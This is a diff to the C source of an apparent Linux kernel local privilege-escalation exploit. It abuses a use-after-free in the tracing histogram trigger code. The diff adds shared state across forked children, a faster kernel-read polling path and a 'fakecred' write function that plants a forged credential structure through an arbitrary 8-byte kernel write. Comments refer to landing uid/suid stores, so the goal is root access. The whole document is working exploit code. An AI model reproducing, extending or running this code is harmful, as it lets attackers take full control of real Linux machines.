@@ -37,6 +37,34 @@
 
 static int g_h2_seq;
 
+/* One page mapped MAP_SHARED before the first fork so write children can
+ * share the power event_file address and their last H1 slot with the parent. */
+static struct cve_shared g_shared_fallback;
+static struct cve_shared *g_shared;
+
+void cve_shared_init(void)
+{
+    void *p;
+
+    if (g_shared)
+        return;
+    p = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
+             MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+    if (p == MAP_FAILED) {
+        g_shared = &g_shared_fallback;
+        return;
+    }
+    memset(p, 0, 4096);
+    g_shared = p;
+}
+
+struct cve_shared *cve_shared(void)
+{
+    if (!g_shared)
+        cve_shared_init();
+    return g_shared;
+}
+
 static void p64(unsigned char *b, unsigned long off, unsigned long long v)
 {
     memcpy(b + off, &v, 8);
@@ -49,7 +77,8 @@ static void p32(unsigned char *b, unsigned long off, unsigned int v)
 
 static int build_payload(unsigned char *b, unsigned long long pay,
                          unsigned long long h3t,
-                         unsigned long long T, unsigned long long V)
+                         unsigned long long T, unsigned long long V,
+                         const unsigned char *cred_img)
 {
     const unsigned long long te_reg = SYM_TRACE_EVENT_REG + g_slide;
     const unsigned long long global = SYM_GLOBAL_TRACE + g_slide;
@@ -108,6 +137,8 @@ static int build_payload(unsigned char *b, unsigned long long pay,
     memcpy(b + 0x540, "zzz", 4);
     memcpy(b + 0x560, "val", 4);
     memcpy(b + 0x570, "int", 4);
+    if (cred_img)
+        memcpy(b + CRED_OFF, cred_img, CRED_IMAGE_LEN);
     return 0;
 }
 
@@ -116,7 +147,10 @@ static int named_h1(unsigned long long *out)
     unsigned long long head = SYM_NAMED_TRIGGERS + g_slide;
     unsigned long long node = 0;
 
-    if (kread64(head, &node) != 0)
+    /* newest first: save_named_trigger() appends, so our fresh h1x sits at
+     * named_triggers.prev; walk backwards instead of through every older
+     * named trigger. */
+    if (kread64(head + 8, &node) != 0)
         return -1;
     for (int i = 0; i < 24; i++) {
         unsigned long long td, namep = 0, cops = 0;
@@ -133,7 +167,7 @@ static int named_h1(unsigned long long *out)
             kread64(td + EVD_CMDOPS, &cops) == 0 &&
             cops == SYM_TRIGGER_HIST_CMD + g_slide)
             return kread64(td + EVD_PRIV, out);
-        if (kread64(td + EVD_NAMED, &node) != 0)
+        if (kread64(td + EVD_NAMED + 8, &node) != 0)
             break;
     }
     return -1;
@@ -141,9 +175,15 @@ static int named_h1(unsigned long long *out)
 
 static int find_fpower(unsigned long long pay, unsigned long long *fp_out)
 {
+    struct cve_shared *sh = cve_shared();
     unsigned long long fp = 0, call = 0, cls = 0, sysp = 0;
     char sys[12];
 
+    /* The power event_file is a static global: keep it across writes. */
+    if (sh->fp) {
+        *fp_out = sh->fp;
+        return 0;
+    }
     if (kread64(pay + HTD_FILE, &fp) != 0 || !is_kernel_ptr(fp))
         return -1;
     if (kread64(fp + TEF_CALL, &call) != 0 || !is_kernel_ptr(call))
@@ -156,6 +196,7 @@ static int find_fpower(unsigned long long pay, unsigned long long *fp_out)
     if (kread_str(sysp, sys, sizeof(sys)) != 0 || strncmp(sys, "power", 5))
         return -1;
     *fp_out = fp;
+    sh->fp = fp;
     return 0;
 }
 
@@ -219,6 +260,36 @@ static int verify_slot(unsigned long long pay, unsigned long long h3t,
     const unsigned long long te_reg = SYM_TRACE_EVENT_REG + g_slide;
     const unsigned long long global = SYM_GLOBAL_TRACE + g_slide;
     int ok = 1;
+
+    /* kfast batch: one gettid batch + one trace read verifies every field. */
+    if (kfast_active()) {
+        unsigned long long a[15], v[15], want[15];
+        int n = 0;
+
+#define VCHK(off, w) do { a[n] = pay + (unsigned long long)(off); \
+                          want[n] = (w); n++; } while (0)
+        VCHK(HTD_FILE, pay + FILE_OFF);
+        VCHK(FILE_OFF + TEF_CALL, pay + CALL_OFF);
+        VCHK(FILE_OFF + TEF_TR, global);
+        VCHK(FILE_OFF + TEF_TRIGGERS, h3t + EVD_LIST);
+        VCHK(FILE_OFF + TEF_TRIGGERS + 8, h3t + EVD_LIST);
+        VCHK(CALL_OFF + TEC_CLASS, pay + CLASS_OFF);
+        VCHK(CALL_OFF + TEC_TP, pay + TP_OFF);
+        VCHK(CALL_OFF + TEC_FLAGS, 0x10);
+        VCHK(CLASS_OFF + TCL_PROBE, pay + PROBE_OFF);
+        VCHK(CLASS_OFF + TCL_REG, te_reg);
+        VCHK(TP_OFF + TP_SCKEY, T);
+        VCHK(TP_OFF + TP_ITER, V);
+        VCHK(TP_OFF + TP_FUNCS, pay + FUNCS_OFF);
+        VCHK(FUNCS_OFF, pay + PROBE_OFF);
+#undef VCHK
+        if (kread_many64(a, v, n) == 0) {
+            for (int i = 0; i < n; i++)
+                if (v[i] != want[i])
+                    return -1;
+            return 0;
+        }
+    }
 
     ok &= kv_check(pay + HTD_FILE + 8, pay + FILE_OFF, 0) == 0;
     ok &= kv_check(pay + FILE_OFF + TEF_CALL + 8, pay + CALL_OFF, 0) == 0;
@@ -590,12 +661,13 @@ static int pin_write_cpu(void)
 }
 
 static int do_prep(const char *name, unsigned long long T, unsigned long long V,
-                   struct prep *p)
+                   const unsigned char *cred_img, struct prep *p)
 {
     unsigned char pl[PAYLOAD_LEN];
     unsigned long long fp = 0;
     char h2cmd[256], delh2[280], tb[4096];
     int ok = 0, pinned, made_top = 0, polls = 0;
+    int pf_ok = 0, pf_bad = 0;
     cpu_set_t allowed;
 
     memset(p, 0, sizeof(*p));
@@ -652,9 +724,14 @@ static int do_prep(const char *name, unsigned long long T, unsigned long long V,
         (void)wr_file(POW, "!hist:name=h1x:keys=common_pid");
         return -1;
     }
+    if (cred_img) {
+        /* First cred write: value is the fake cred embedded in this payload. */
+        V = p->pay + CRED_OFF;
+        p->V = V;
+    }
     wlog("[hist] prep %s: pay=%#llx h3t=%#llx T=%#llx V=%#llx\n",
          name, p->pay, p->h3t, T, V);
-    build_payload(pl, p->pay, p->h3t, T, V);
+    build_payload(pl, p->pay, p->h3t, T, V, cred_img);
 
     /* Pre-open the parent's top-up pairs and start the capture helpers BEFORE
      * H1 is freed: after this point the only allocations on our side are the
@@ -683,6 +760,13 @@ static int do_prep(const char *name, unsigned long long T, unsigned long long V,
      * before the free happens on the pinned CPU. */
     usleep(10000);
 
+    /* Build the persistent poller before H1 is freed so polling allocates no
+     * 2024-byte hist object while the freed slot is being captured. */
+    if (pfast_setup(p->pay + HTD_FILE) == 0)
+        pf_ok = 1;
+    else
+        wlog("[hist] prep %s: pfast unavailable, using slow poll\n", name);
+
     /* Delete H1 -> frees its hist_trigger_data; H2 keeps the dangling ref.
      * The helpers are already cycling on every CPU when kfree() happens. */
     (void)wr_file(POW, "!hist:name=h1x:keys=common_pid");
@@ -693,10 +777,26 @@ static int do_prep(const char *name, unsigned long long T, unsigned long long V,
 
         for (;;) {
             unsigned long long e0 = 0;
+            int r;
 
             polls++;
-            if (kread64(p->pay + HTD_FILE, &e0) == 0 &&
-                e0 == p->pay + FILE_OFF) {
+            if (pf_ok) {
+                r = pfast_read64(&e0);
+                if (r != 0) {
+                    pf_bad++;
+                    if (pf_bad >= 8) {
+                        /* Never spin out the whole budget on a poller that
+                         * produces nothing: recover to the slow reader. */
+                        pfast_cleanup();
+                        pf_ok = 0;
+                        wlog("[hist] prep %s: pfast poll unproductive, slow poll\n",
+                             name);
+                    }
+                }
+            } else {
+                r = kread64(p->pay + HTD_FILE, &e0) == 0 ? 0 : -1;
+            }
+            if (r == 0 && e0 == p->pay + FILE_OFF) {
                 hit = 1;
                 break;
             }
@@ -710,15 +810,17 @@ static int do_prep(const char *name, unsigned long long T, unsigned long long V,
                                   CAPTURE_PER_CPU_TOPUP, pinned);
         if (!hit) {
             unsigned long long e0 = 0;
+            int r = pf_ok ? pfast_read64(&e0)
+                          : (kread64(p->pay + HTD_FILE, &e0) == 0 ? 0 : -1);
 
-            if (kread64(p->pay + HTD_FILE, &e0) == 0 &&
-                e0 == p->pay + FILE_OFF)
+            if (r == 0 && e0 == p->pay + FILE_OFF)
                 hit = 1;
         }
+        pfast_cleanup();
         wlog("[hist] prep %s: capture %s polls=%d topup=%d\n",
              name, hit ? "hit" : "miss", polls, made_top);
         if (hit)
-            ok = verify_slot(p->pay, p->h3t, T, V) == 0;
+            ok = verify_slot(p->pay, p->h3t, T, p->V) == 0;
     }
     if (!ok) {
         unsigned long long e0 = 0;
@@ -728,10 +830,11 @@ static int do_prep(const char *name, unsigned long long T, unsigned long long V,
         if (kread64(p->pay + HTD_FILE, &e0) == 0 &&
             e0 == p->pay + FILE_OFF) {
             usleep(10000);
-            ok = verify_slot(p->pay, p->h3t, T, V) == 0;
+            ok = verify_slot(p->pay, p->h3t, T, p->V) == 0;
         }
     }
     if (!ok) {
+        pfast_cleanup();
         capture_stop(&p->cap);
         if (rd_file(POW, tb, sizeof(tb)) == 0 && strstr(tb, "name=h1x")) {
             wlog("[!] prep %s: del_h1 was a no-op; rolling back\n", name);
@@ -793,10 +896,17 @@ static int verify_target(unsigned long long T, unsigned long long V, int verify,
  * One complete UAF write: fork a child that preps, fires, verifies the target
  * and then parks forever holding its payload sockets.  Returns 0 only after the
  * child confirmed the readback.
+ *
+ * cred_img != NULL embeds that 0xB0-byte fake credential at pay+CRED_OFF and
+ * writes pay+CRED_OFF as the target value (the slot address is known only
+ * after H1 is allocated inside do_prep()).
  */
-int hist_write8(unsigned long long T, unsigned long long V, const char *tag,
-                int verify)
+static int write8_common(unsigned long long T, unsigned long long V,
+                         const char *tag, int verify,
+                         const unsigned char *cred_img,
+                         unsigned long long *pay_out)
 {
+    struct cve_shared *sh = cve_shared();
     int fds[2];
     pid_t pid;
     char name[24];
@@ -808,7 +918,11 @@ int hist_write8(unsigned long long T, unsigned long long V, const char *tag,
         wlog("[!] write %s: pipe failed errno=%d\n", tag, errno);
         return -1;
     }
-    wlog("[hist] write %s: target=%#llx value=%#llx\n", tag, T, V);
+    if (cred_img)
+        wlog("[hist] write %s: target=%#llx value=pay+%#llx\n",
+             tag, T, (unsigned long long)CRED_OFF);
+    else
+        wlog("[hist] write %s: target=%#llx value=%#llx\n", tag, T, V);
     pid = fork();
     if (pid < 0) {
         wlog("[!] write %s: fork failed errno=%d\n", tag, errno);
@@ -818,27 +932,30 @@ int hist_write8(unsigned long long T, unsigned long long V, const char *tag,
     }
     if (pid == 0) {
         struct prep p;
-        unsigned long long back = 0;
+        unsigned long long back = 0, eff_v = V;
         unsigned char status = 1;
 
         /* Close every inherited fd except the status pipe.  A parked write
          * child holding the mode_run worker's wake pipe keeps the worker
-         * blocked in read(3) on abort, where kill(SIGKILL) is denied once the
-         * uid/suid stores landed; closing it here lets the parent's close()
-         * EOF the worker and waitpid return. */
+         * blocked in read(3) on abort; closing it here lets the parent's
+         * close() EOF the worker and waitpid return. */
         for (int fd = 3; fd < 256; fd++)
             if (fd != fds[1])
                 close(fd);
-        if (do_prep(name, T, V, &p) == 0) {
+        kread_after_fork();
+        if (do_prep(name, T, V, cred_img, &p) == 0) {
+            eff_v = p.V;
             (void)do_fire(&p);
-            if (verify_target(T, V, verify, &back) == 0) {
+            if (verify_target(T, eff_v, verify, &back) == 0) {
                 wlog("[+] write %s: readback=%#llx verified\n", tag, back);
                 status = 0;
+                sh->last_pay = p.pay;
             } else {
                 wlog("[!] write %s: readback=%#llx mismatch (want %#llx)\n",
-                     tag, back, V);
+                     tag, back, eff_v);
             }
         }
+        kread_close_fds();
         if (write(fds[1], &status, 1) != 1) {
             /* parent gone */
         }
@@ -872,12 +989,27 @@ int hist_write8(unsigned long long T, unsigned long long V, const char *tag,
     if (pr > 0)
         (void)read(fds[0], &res, 1);
     close(fds[0]);
-    if (res == 0)
+    if (res == 0) {
+        if (pay_out)
+            *pay_out = sh->last_pay;
         return 0; /* child stays parked on purpose */
+    }
     if (pr > 0)
         (void)waitpid(pid, NULL, 0);
     wlog("[!] write %s: failed\n", tag);
     return -1;
+}
+
+int hist_write8(unsigned long long T, unsigned long long V, const char *tag,
+                int verify)
+{
+    return write8_common(T, V, tag, verify, NULL, NULL);
+}
+
+int hist_write8_fakecred(unsigned long long T, const unsigned char *cred_img,
+                         unsigned long long *pay_out, const char *tag)
+{
+    return write8_common(T, 0, tag, VERIFY_EXACT, cred_img, pay_out);
 }
 
 int cve_leftover_check(void)
@@ -921,6 +1053,9 @@ int cve_prepare(void)
         wlog("[!] cannot create synthetic event '%s' errno=%d\n", CVE_SYNTH, errno);
         return -1;
     }
+    /* Build hbv once in the parent so every forked write child inherits the
+     * ready flag (no SYN scan per read). */
+    kread_prepare();
     return 0;
 }
 
